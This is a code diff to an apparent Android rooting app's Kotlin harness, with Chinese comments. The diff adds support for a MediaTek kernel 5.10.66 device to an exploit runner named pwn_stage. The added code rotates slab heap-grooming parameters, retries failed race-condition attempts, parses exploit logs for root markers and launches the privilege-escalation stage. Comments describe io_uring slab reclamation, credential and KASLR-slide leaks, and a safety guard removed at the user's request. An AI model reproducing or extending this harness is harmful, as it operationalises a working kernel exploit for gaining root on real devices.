@@ -2740,6 +2740,19 @@ done
                 "KP_BEHIND_SIZE=$bsz KP_AUX_B_SIZE=$auxB " +
                 "REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
         }
+        // ROD-W09 (ge639f4185278, MTK mt6895 / 5.10.66-android12-9)：
+        // 【2027-01-01 15:58 日志】默认 prefill=2048/groom=20 跑满全量扫描 STEP_ALL_FAILED，
+        // 门限 total=1605/ooo1=120、6 组全绿门限但 RACEPOST 恒 rmem=1344 bl=0 root=0，
+        // 0 次真 rmem=0 —— 与 5.15.180 同属 slab 相位不匹配假阳性。
+        // pwn_stage_rod.c:2140 已支持运行时 REBIRTH_PREFILL_PLAIN / REBIRTH_GROOM_WAIT_MS，
+        // 这里按 6 档相位轮换，首轮用已在三簇平台验证的 2560/40，末档保留原默认 2048/20。
+        val rodKernel = deviceInfo().kernel.contains("ge639f4185278")
+        fun rodScanEnv(phase: Int): String {
+            val p = intArrayOf(2560, 2304, 2816, 1792, 3072, 2048)[phase % 6]
+            val g = intArrayOf(40, 25, 60, 30, 15, 20)[phase % 6]
+            return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
+                "REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+        }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
             // 会让 setsid 把 "REBIRTH_SCAN=1" 当作可执行文件名，报 No such file 后什么都没跑。
@@ -2847,6 +2860,8 @@ done
             // 5.15.180：首轮门限窗口打开但 0 次 rmem=0（全 rmem=1344 假阳性）时，
             // 自动重启并轮换 prefill/groom 相位重试一次，错开 slab 相位。
             var rmemZeroPhaseRetries = 0
+            // ROD-W09 5.10.66：STEP_ALL_FAILED 且 0 次 rmem=0 时轮换 prefill/groom 相位重试。
+            var rodPhaseRetries = 0
             // 【2026-12-21 PGT-AN10】Stage A 跑通后会进入第二个 attempt 准备 Stage B，
             // 这段准备过程没有任何进度行（pwn_stage 的 make_window_holder / aux 线程
             // 都不打印），旧看门狗按普通 20s 停滞直接 kill，把已拿到的 cred/slide 一起
@@ -2892,6 +2907,30 @@ done
                     onProgress("提权成功 PWN_SUCCESS")
                     return true
                 }
+                // ROD-W09：STEP_ALL_FAILED 且全轮 0 次真 rmem=0（恒 rmem=1344 假阳性）时，
+                // 说明竞态窗口已开但 slab 相位不匹配，轮换 prefill/groom 相位重扫（最多 5 次）。
+                if (rodKernel && terminal.contains("STEP_ALL_FAILED") && rodPhaseRetries < 5 &&
+                    runCatching {
+                        execSafe("grep -ac 'RACEPOST .* rmem=0 ' $DEV/pwn_auto.log 2>/dev/null").trim().toIntOrNull() ?: 0
+                    }.getOrDefault(0) == 0
+                ) {
+                    rodPhaseRetries++
+                    dumpDiagnostics(terminal)
+                    killPwn()
+                    onProgress("全量扫描 0 次 rmem=0（slab 相位假阳性），轮换 prefill/groom 相位重试 $rodPhaseRetries/5…")
+                    Thread.sleep(1500)
+                    startStage(rodScanEnv(rodPhaseRetries))
+                    val t = System.currentTimeMillis()
+                    stageStart = t
+                    deadline = t + timeoutMs
+                    lastProgress = ""
+                    hasProgress = false
+                    lastAttempt = -1
+                    lastChange = t
+                    stageAReady = false
+                    stageAReadyAt = 0L
+                    continue
+                }
                 if (terminal.isNotEmpty()) {
                     // 【2026-12-20】竞态已命中（STEP_ROOT / root=1）但 Stage A 二次采样
                     // 偶发 poison 导致的 QUARANTINE，属可恢复的时序抖动，自动重启最多重试 2 次。
@@ -2899,7 +2938,7 @@ done
                     val hitRaceButSampleFailed = terminal.contains("QUARANTINE") &&
                         terminal.contains("stage A leak invalid") &&
                         execSafe("grep -aE 'STEP_ROOT|root=1' $DEV/pwn_auto.log | head -1").trim().isNotEmpty()
-                    val maxQuarantine = if (lgeKernel || slowSoc) 6
+                    val maxQuarantine = if (lgeKernel || slowSoc || rodKernel) 6
                         else if (agi240Kernel || is515Default) 4 else 2
                     if (hitRaceButSampleFailed && quarantineRetries < maxQuarantine) {
                         quarantineRetries++
@@ -2911,7 +2950,7 @@ done
                         // 【2026-12-25 LGE】LGE 同样走全量扫描，仅在重试时轮换 prefill/groom 相位
                         // 规避 slab 相位不匹配导致的 'B' 哨兵，不再锁定单一 CPU 组合。
                         onProgress(
-                            if (lgeKernel || slowSoc)
+                            if (lgeKernel || slowSoc || rodKernel)
                                 "竞态已命中但 Stage A 读回 'B' 哨兵，全量扫描并轮换 prefill/groom 相位重试 $quarantineRetries/$maxQuarantine…"
                             else
                                 "竞态已命中但二次采样偶发失效，自动重启全量扫描重试 $quarantineRetries/$maxQuarantine…"
@@ -2923,10 +2962,11 @@ done
                         // 【2026-12-26 按用户要求】撤掉 App 层「危险描述符已隔离」守卫，
                         // QUARANTINE 后不再因 pgrep 仍存活而收口，按各机型策略继续自动重试。
                         // 多等一点让上一轮 2500+ io_uring 环释放的 slab 页真正归还 buddy
-                        Thread.sleep(if (lgeKernel || slowSoc) 1500 else 500)
+                        Thread.sleep(if (lgeKernel || slowSoc || rodKernel) 1500 else 500)
                         startStage(
                             when {
                                 slowSoc -> slowScanEnv(quarantineRetries)
+                                rodKernel -> rodScanEnv(quarantineRetries)
                                 agi175Kernel -> agi175ScanEnv(quarantineRetries)
                                 agi240Kernel -> agi240ScanEnv(quarantineRetries)
                                 is515180 -> phase515180Env(quarantineRetries)
@@ -3063,6 +3103,11 @@ done
                 }
                 runStage(env, label, exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 240_000L)
             }
+            rodKernel -> runStage(
+                rodScanEnv(0),
+                "启动 pwn_stage_rod（5.10.66 全量扫描 + prefill=2560/groom=40ms 相位轮换）…",
+                exploitTimeoutMs, 30_000L, fatalOnMiss = true
+            )
             else -> runStage(
                 "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ",
                 "启动 pwn_stage（自动适配 CPU 组合，成功组合已前置）…",
